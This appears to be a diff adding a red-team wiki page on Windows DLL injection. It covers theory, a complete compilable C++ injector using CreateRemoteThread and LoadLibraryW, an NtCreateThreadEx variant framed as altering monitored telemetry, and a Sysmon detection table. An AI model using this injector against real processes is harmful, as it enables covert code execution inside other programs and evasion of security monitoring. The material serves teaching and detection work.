@@ -1,6 +1,200 @@
 ---
 title: "DLL Injection"
-wip: true
-icon: Construction
+description: "Classic remote DLL injection with VirtualAllocEx, WriteProcessMemory and CreateRemoteThread - MITRE ATT&CK T1055.001"
 ---
 
+## Theory
+
+**DLL injection** is the process of forcing another process to load a dynamic-link library. The target calls `LoadLibraryW` (or the native `LdrLoadDll`) on an attacker-supplied path, the Windows loader maps the DLL into the target's address space, and the DLL's `DllMain` runs with `DLL_PROCESS_ATTACH`. From that point the injected code is ordinary code in the target process: it shares the target's token, handles, memory and network connections.
+
+This is the oldest and most visible member of the [process injection](/redteam/weapon/code-and-process-injection) family. It is visible because the DLL is a real, disk-backed module: it appears in the target's module list (the PEB loader data), and an image-load event is generated when it is mapped. That is the trade-off against [reflective DLL injection](/redteam/weapon/code-and-process-injection/reflective-dll-injection), which maps the image without telling the loader.
+
+### The API chain
+
+The classic remote-thread variant needs five steps:
+
+```
+OpenProcess
+   │
+   ├─ VirtualAllocEx            allocate memory for the DLL path
+   │
+   ├─ WriteProcessMemory        copy the UTF-16 path into the target
+   │
+   ├─ GetProcAddress            resolve LoadLibraryW in kernel32
+   │
+   └─ CreateRemoteThread        target thread starts at LoadLibraryW(path)
+```
+
+`CreateRemoteThread` receives a start address and a single argument. The start address is `LoadLibraryW`, and the argument is the remote buffer holding the DLL path. When the thread runs, `LoadLibraryW` maps the DLL and returns; the thread then exits.
+
+### Why the address is valid in another process
+
+The injector resolves `LoadLibraryW` in its *own* `kernel32.dll` and passes that address to the target. This works because system DLLs are loaded at the same base address in every process of the same boot session - the system-wide ASLR seed is shared for known system images. The address of `kernel32!LoadLibraryW` is therefore the same in the injector and the target.
+
+That assumption is not universal. It can break across sessions, for AppContainer/package processes, for some WOW64 transitions, and after certain image rebases. Robust injectors either resolve the remote `kernel32` base by walking the target's PEB, or avoid the issue by injecting a position-independent stub that resolves `LoadLibrary` itself.
+
+### Prerequisites and constraints
+
+* **Bitness.** A 32-bit injector cannot pass a 32-bit `LoadLibraryW` address to a 64-bit target, and vice versa. The injector and target must match, or the injector must use a cross-bitness stub.
+* **Access rights.** `OpenProcess` needs at least `PROCESS_CREATE_THREAD`, `PROCESS_QUERY_INFORMATION`, `PROCESS_VM_OPERATION`, `PROCESS_VM_WRITE` and `PROCESS_VM_READ`. `PROCESS_ALL_ACCESS` is convenient but noisier and more likely to be denied.
+* **Privilege.** Injecting into a process running as another user, or at a higher integrity level, requires `SeDebugPrivilege` (administrator) and can still be blocked for protected processes (PPL).
+* **Path accessibility.** The DLL path must be resolvable in the target's context - a UNC path or a local path the target can read. A path only the injector can see fails inside `LoadLibraryW`. A bare filename is resolved by the *target's* DLL search order, not the injector's; use a full path to avoid loading the wrong DLL.
+* **Dependencies.** The DLL's own dependencies must resolve in the target. A DLL that imports a library not present in the target will fail to load.
+* **Architecture and integrity.** The target's process mitigation policies (ACG, CIG, PPL) can block unsigned DLLs entirely.
+
+### Related techniques
+
+[Reflective DLL injection](/redteam/weapon/code-and-process-injection/reflective-dll-injection) maps the DLL without the loader; [module stomping](/redteam/weapon/code-and-process-injection/module-stomping-shellcode-injection) loads a legitimate DLL and overwrites its entry point; [process hollowing](/redteam/weapon/code-and-process-injection/process-hollowing) maps a replacement image into a suspended process; and [APC injection](/redteam/weapon/code-and-process-injection/ntqueueapcthread-and-nttestalert-shellcode-execution) queues execution on an existing thread instead of creating one.
+
+### ATT&CK mapping
+
+MITRE ATT&CK classifies this as **[T1055.001 - Dynamic-link Library Injection](https://attack.mitre.org/techniques/T1055/001/)**. The same primitive - getting a target to call `LoadLibrary` - is also the basis of [SetWindowsHookEx injection](/redteam/weapon/code-and-process-injection/setwindowhookex-injection) and the load step of [module stomping](/redteam/weapon/code-and-process-injection/module-stomping-shellcode-injection).
+
+## Practice
+
+### Remote DLL injection (C++)
+
+The following injector opens the target, writes the DLL path, and starts a remote thread at `LoadLibraryW`.
+
+```cpp
+#include <windows.h>
+#include <iostream>
+#include <string>
+
+int main(int argc, char* argv[]) {
+    if (argc != 2) {
+        std::cerr << "usage: injector.exe <pid>\n";
+        return 1;
+    }
+
+    DWORD pid = static_cast<DWORD>(std::stoul(argv[1]));
+    const wchar_t* dllPath = L"C:\\path\\to\\payload.dll";
+    SIZE_T pathSize = (wcslen(dllPath) + 1) * sizeof(wchar_t);
+
+    HANDLE hProcess = OpenProcess(
+        PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION |
+        PROCESS_VM_OPERATION  | PROCESS_VM_WRITE | PROCESS_VM_READ,
+        FALSE, pid);
+    if (!hProcess) {
+        std::cerr << "OpenProcess failed: " << GetLastError() << "\n";
+        return 1;
+    }
+
+    // 1. Space for the DLL path in the target.
+    LPVOID remotePath = VirtualAllocEx(
+        hProcess, nullptr, pathSize,
+        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!remotePath) {
+        std::cerr << "VirtualAllocEx failed: " << GetLastError() << "\n";
+        CloseHandle(hProcess);
+        return 1;
+    }
+
+    // 2. Copy the UTF-16 path into the target.
+    if (!WriteProcessMemory(hProcess, remotePath, dllPath, pathSize, nullptr)) {
+        std::cerr << "WriteProcessMemory failed: " << GetLastError() << "\n";
+        VirtualFreeEx(hProcess, remotePath, 0, MEM_RELEASE);
+        CloseHandle(hProcess);
+        return 1;
+    }
+
+    // 3. Resolve LoadLibraryW in our own kernel32. System DLLs share a
+    //    base address across processes, so the address is valid remotely.
+    HMODULE hKernel32 = GetModuleHandleW(L"kernel32.dll");
+    auto loadLibrary = reinterpret_cast<LPTHREAD_START_ROUTINE>(
+        GetProcAddress(hKernel32, "LoadLibraryW"));
+    if (!loadLibrary) {
+        std::cerr << "GetProcAddress(LoadLibraryW) failed\n";
+        VirtualFreeEx(hProcess, remotePath, 0, MEM_RELEASE);
+        CloseHandle(hProcess);
+        return 1;
+    }
+
+    // 4. Start the remote thread at LoadLibraryW(path).
+    HANDLE hThread = CreateRemoteThread(
+        hProcess, nullptr, 0, loadLibrary, remotePath, 0, nullptr);
+    if (!hThread) {
+        std::cerr << "CreateRemoteThread failed: " << GetLastError() << "\n";
+        VirtualFreeEx(hProcess, remotePath, 0, MEM_RELEASE);
+        CloseHandle(hProcess);
+        return 1;
+    }
+
+    WaitForSingleObject(hThread, INFINITE);
+
+    // 5. Clean up. The DLL stays loaded in the target; only the path
+    //    buffer is ours to free.
+    VirtualFreeEx(hProcess, remotePath, 0, MEM_RELEASE);
+    CloseHandle(hThread);
+    CloseHandle(hProcess);
+
+    std::cout << "LoadLibraryW returned; DLL should be loaded in PID "
+              << pid << "\n";
+    return 0;
+}
+```
+
+Compile with:
+
+```bash
+x86_64-w64-mingw32-g++ injector.cpp -o injector.exe -static
+```
+
+### Lower-level variant: NtCreateThreadEx
+
+`CreateRemoteThread` is a thin wrapper over `NtCreateThreadEx` and is one of the most heavily monitored Windows APIs. Replacing it with a direct `NtCreateThreadEx` call changes the userland telemetry path (though ETW and EDR kernel callbacks can still see thread creation):
+
+```cpp
+using pNtCreateThreadEx = NTSTATUS (NTAPI*)(
+    PHANDLE, ACCESS_MASK, POBJECT_ATTRIBUTES, HANDLE,
+    PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+
+auto NtCreateThreadEx = reinterpret_cast<pNtCreateThreadEx>(
+    GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtCreateThreadEx"));
+
+HANDLE hThread = nullptr;
+NtCreateThreadEx(&hThread, GENERIC_EXECUTE, nullptr, hProcess,
+                 loadLibrary, remotePath, 0, 0, 0, 0, nullptr);
+```
+
+The remote thread still starts at `kernel32!LoadLibraryW`, so the injection is functionally identical. Only the API used to create the thread changes.
+
+### Practical notes
+
+`CreateRemoteThread` returns a handle even if the target fails to load the DLL. Check `GetExitCodeThread`: the exit code is the low 32 bits of the `HMODULE` returned by `LoadLibraryW`, and `0` means the load failed - for example, because the path was not reachable or a dependency was missing.
+
+<Callout type="info">
+
+The DLL is loaded by the target's normal loader, so it appears in the PEB module list and `EnumProcessModules`. That is useful for reliability (the DLL's imports, TLS and exception handlers are set up correctly) and bad for stealth (the module and its path are visible to any tool that enumerates modules).
+
+</Callout>
+
+<Callout type="warn">
+
+`LoadLibraryW` holds the loader lock while it runs. Injecting into a process that is itself in the middle of a loader operation can deadlock the target. The same applies to `DllMain`: keep the injected DLL's `DllMain` minimal and never call `LoadLibrary` from it.
+
+</Callout>
+
+## Detection
+
+| Indicator | Source |
+|---|---|
+| Remote thread created in another process | Sysmon event **8** (CreateRemoteThread): `SourceImage`, `TargetImage`, `StartAddress`, `StartModule`, `StartFunction` |
+| Thread starts in `kernel32.dll!LoadLibraryW` | Sysmon event **8** - `StartModule` / `StartFunction` are populated when the start address resolves to a known export |
+| Handle opened to another process with VM write / thread creation rights | Sysmon event **10** (ProcessAccess): `GrantedAccess` containing `0x0002` (CREATE_THREAD), `0x0008` (VM_OPERATION), `0x0020` (VM_WRITE); common combined values include `0x1F0FFF` and `0x1FFFFF` |
+| DLL loaded into an unexpected process | Sysmon event **7** (ImageLoad): `ImageLoaded` path outside `System32`, unsigned or missing signature |
+| DLL path written into the target | EDR userland/ETW telemetry for `VirtualAllocEx` + `WriteProcessMemory`; scan for a UTF-16 path in private memory |
+| Module appears in the target's PEB | `EnumProcessModules`, Process Explorer, Volatility `dlllist` - the definitive difference from reflective injection |
+
+The combination that matters is **remote thread + LoadLibrary start address + unusual image load**. Any one of those alone has legitimate causes; the three together are the classic DLL injection signature.
+
+## Resources
+
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/win32/api/libloaderapi/nf-libloaderapi-loadlibraryw" title="LoadLibraryW function | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-createremotethread" title="CreateRemoteThread function | Microsoft Learn" description="learn.microsoft.com" />
+<ResourceCard href="https://attack.mitre.org/techniques/T1055/001/" title="Dynamic-link Library Injection, Sub-technique T1055.001 - MITRE ATT&CK" description="attack.mitre.org" />
+<ResourceCard href="https://www.ired.team/offensive-security/code-injection-process-injection/dll-injection" title="DLL Injection | Red Team Notes" description="www.ired.team" />
+
+<Card href="/redteam/weapon/code-and-process-injection/reflective-dll-injection" title="Reflective DLL Injection" />
+<Card href="/redteam/weapon/code-and-process-injection/createremotethread-injection" title="CreateRemoteThread Injection" />
+<Card href="/redteam/weapon/code-and-process-injection/setwindowhookex-injection" title="SetWindowsHookEx Injection" />
